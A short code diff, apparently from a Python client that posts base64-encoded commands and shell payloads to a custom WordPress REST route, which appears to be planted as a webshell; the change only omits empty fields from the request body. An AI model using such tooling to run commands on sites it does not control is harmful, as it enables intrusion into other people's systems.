@@ -690,14 +690,14 @@ add_action('rest_api_init', function () {{
         command_headers = {"Content-Type": "application/json"}
         if self.user_agent:
             command_headers["User-Agent"] = self.user_agent
+        body = {}
+        if command is not None:
+            body["c"] = payload_b64
+        if shell_payload:
+            body["s"] = shell_payload
         command_request = urllib.request.Request(
             f"{self.base_url}/?rest_route=/{namespace}/{command_route}",
-            data=json.dumps(
-                {
-                    "c": payload_b64,
-                    "s": shell_payload,
-                }
-            ).encode(),
+            data=json.dumps(body).encode(),
             headers=command_headers,
             method="POST",
         )
